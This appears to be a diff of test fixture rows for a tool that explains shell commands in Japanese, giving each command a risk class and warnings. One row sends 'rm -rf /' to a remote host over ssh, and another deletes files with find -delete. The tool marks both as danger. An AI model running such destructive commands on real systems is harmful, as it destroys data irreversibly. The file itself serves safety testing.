+aws ssm send-command --document-name AWS-UpdateSSMAgent --targets Key=tag:a,Values=b	change	条件 `Key=tag:a,Values=b` に合う、すべてのマシンで、`AWS-UpdateSSMAgent` のルールで、コマンドを動かす	
+aws ssm send-command	change	たくさんのマシンで、まとめてコマンドを動かす	
+aws ecs execute-command --cluster c	maybe	動いているコンテナの中で、コマンドを動かす（クラスター `c` の中で行う）	
+aws ecs execute-command --cluster c --task t --container app --interactive --command "$c"	maybe	タスク `t` のコンテナ `app` の中で、`"$c"` を動かす（クラスター `c` の中で行う。打ったものを、そのまま渡せるようにする）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+aws ecs execute-command --cluster c --task t --interactive --command /bin/sh	maybe	タスク `t` のコンテナの中で、`/bin/sh` を動かす（クラスター `c` の中で行う。打ったものを、そのまま渡せるようにする）	
+cat <<'E' | ssh h bash\nrm -rf /\nE	maybe	下に書いた文をそのまま出力する | `h` につないで、前のコマンドの出力を、コマンドとして実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+cat <<E | ssh h bash\nls\nE	maybe	下に書いた文をそのまま出力する | `h` につないで、前のコマンドの出力を、コマンドとして実行する	
+if $(grep -q a b); then ls; fi	maybe	条件によって、することを分ける		> 次の条件が成り立つとき | >> 次のコマンドの出力を、コマンドとして実行する | >>> `b` から、`a` を含む行があるかだけを調べる（何も表示しない） | >> 今いるディレクトリの一覧を表示する
+[[ $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x ]]	-	`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない（同じように、あと 13 個の条件が続く）かを調べる	
+[[ $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && $x && ! ( $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y || $y ) ]]	-	`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない、かつ、`$x` が空の文字ではない（同じように、あと 18 個の条件が続く）かを調べる	
+sed -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' -e 's/a/b/' f	read	`f` の各行を編集して出力する（元のファイルは変えない）: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。続けて、`a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。同じように、あと 13 個の編集が続く	
+find . -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a -o -name a	read	`.` の中から、名前が `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` など 33 個のどれかに合うものを探して、名前を表示する	
+grep -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a -e a f	read	`f` から、`a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` か `a` など 33 個のどれかを含む行を選んで表示する	
+find . -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -o -name a -mtime 1 -delete	change	`.` の中から、名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のものを探して、消す（元に戻せない）（「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」か「名前が `a` に合い、最後に中身を更新したのが 1 日以上、2 日より短い前のもの」など 32 個のどれかには、何もしない）	danger 見つけたものを消します。元に戻せません。先に `-delete` を外して、対象を確かめてください | pitfall `-delete` は、`-o` の後ろの条件に合うものだけにします。前の条件に合うものにもするなら、条件全体を `\( … \)` で囲んでください
